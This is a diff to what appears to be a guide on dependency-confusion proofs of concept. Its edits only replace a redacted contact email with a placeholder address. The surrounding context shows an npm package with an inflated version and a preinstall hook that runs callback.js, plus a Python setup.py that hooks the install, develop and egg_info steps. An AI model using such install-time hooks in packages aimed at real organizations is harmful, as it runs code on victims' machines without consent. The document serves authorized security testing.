@@ -214,7 +214,7 @@ curl -s "https://registry.npmjs.org/@targetcorp%2ftest-package" | jq '.error'
 {
   "name": "corp-internal-utils",
   "version": "999.0.0",
-  "description": "Security research - dependency confusion PoC - contact <EMAIL-REDACTED>",
+  "description": "Security research - dependency confusion PoC - contact security@researcher.example",
   "scripts": {
     "preinstall": "node callback.js || true"
   }
@@ -314,7 +314,7 @@ class EggInfoHook(egg_info):
 
 setup(
     name=PKG, version="9999.0.0",
-    description="Security research PoC -- dependency confusion -- contact <EMAIL-REDACTED>",
+    description="Security research PoC -- dependency confusion -- contact security@researcher.example",
     cmdclass={"install": InstallHook, "develop": DevelopHook, "egg_info": EggInfoHook},
 )
 ```
@@ -522,7 +522,7 @@ Include in every PoC package published to a public registry:
 ```
 Security Research - Dependency Confusion Proof of Concept.
 Authorized security assessment. No malicious functionality. Sends a DNS/HTTP
-callback to a researcher-controlled server. Contact: <EMAIL-REDACTED>
+callback to a researcher-controlled server. Contact: security@researcher.example
 Report reference: [ENGAGEMENT-ID]
 ```
 
